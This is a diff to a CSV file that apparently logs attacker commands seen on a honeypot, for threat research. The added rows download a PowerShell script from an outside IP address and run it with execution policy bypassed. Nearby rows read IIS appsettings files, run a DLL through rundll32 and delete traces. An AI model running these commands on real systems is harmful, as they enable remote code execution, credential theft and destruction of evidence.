@@ -2129,6 +2129,8 @@ powershell -NoProfile -Command echo NMSgjqza,other,3,1,2026-12-17,2026-12-17,llm
 "(for /r C:\inetpub %f in (appsettings*.json) do @type ""%f"") > %TEMP%\zym 2> %TEMP%\zyme & echo NEMESIIS-END>>%TEMP%\o",other,2,1,2026-12-18,2026-12-18,canned
 (hostname&whoami) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,2,1,2026-12-16,2026-12-16,canned
 (hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,2,2,2026-12-18,2026-12-18,canned
+"(powershell -NoP -Command ""try{iwr -UseBasicParsing http://103.235.75.153:18080/r.ps1 -OutFile C:\ProgramData\r.ps1; (Get-Item C:\ProgramData\r.ps1).Length}catch{$_.Exception.Message}"") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",download,2,1,2026-12-19,2026-12-19,canned
+(powershell -NoP -ExecutionPolicy Bypass -File C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,other,2,1,2026-12-19,2026-12-19,canned
 (powershell.exe ls C:\Windows\Temp\GnKXWU.dll) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o,other,2,1,2026-12-15,2026-12-15,canned
 "(rundll32.exe C:\Windows\Temp\GnKXWU.dll,DlgProcessExW) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o",execution,2,1,2026-12-15,2026-12-15,canned
 "(start """" /b cmd /c ""ping -n 3 <honeypot> >nul & del /f /q %TEMP%\o %TEMP%\e >nul 2>&1 & del /f /q %windir%\temp\o %windir%\temp\e >nul 2>&1 & rd /s /q c:\windows\temp\DiagOutputDir >nul 2>&1"") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",other,2,2,2026-12-18,2026-12-18,canned
